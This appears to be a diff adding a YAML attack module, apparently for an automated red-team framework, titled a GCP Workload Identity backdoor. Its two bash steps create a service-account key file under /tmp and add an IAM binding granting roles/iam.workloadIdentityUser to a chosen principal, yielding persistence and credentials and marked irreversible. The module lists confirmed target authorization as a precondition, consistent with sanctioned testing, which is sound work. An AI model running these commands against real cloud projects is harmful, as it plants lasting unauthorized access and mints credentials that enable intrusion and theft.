@@ -1,0 +1,44 @@
+id: gcp-workload-identity-backdoor
+match:
+  asset_type:
+    - service
+  prior_state:
+    - target-authorization-confirmed
+    - cloud-provider
+vars:
+  - gcp_project
+  - gcp_sa_email
+  - gcp_workload_principal
+notes: "Workload Identity persistence in {gcp_project}: creates a key file for {gcp_sa_email} and binds {gcp_workload_principal} with roles/iam.workloadIdentityUser. Reports the key file path and binding outcome only; the private key is never printed. High noise (N4-5). No LLM calls."
+noise: 4
+entry: admin
+produces:
+  - persistence
+  - creds
+reversible: false
+preconditions:
+  - caller-holds-admin-role
+steps:
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        set +e
+        key="/tmp/forge-sa-{task_id}.json"
+        gcloud iam service-accounts keys create "$key" --iam-account={gcp_sa_email} --project={gcp_project} --quiet >/dev/null 2>&1
+        if [ $? -eq 0 ]; then echo "sa_key_created path=$key account={gcp_sa_email}"; else echo "sa_key_created=denied"; fi
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        set +e
+        gcloud iam service-accounts add-iam-policy-binding {gcp_sa_email} --project={gcp_project} \
+          --member="serviceAccount:{gcp_workload_principal}" \
+          --role=roles/iam.workloadIdentityUser --quiet >/dev/null 2>&1
+        if [ $? -eq 0 ]; then echo "workload_identity_binding=created principal={gcp_workload_principal}"; else echo "workload_identity_binding=denied"; fi
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
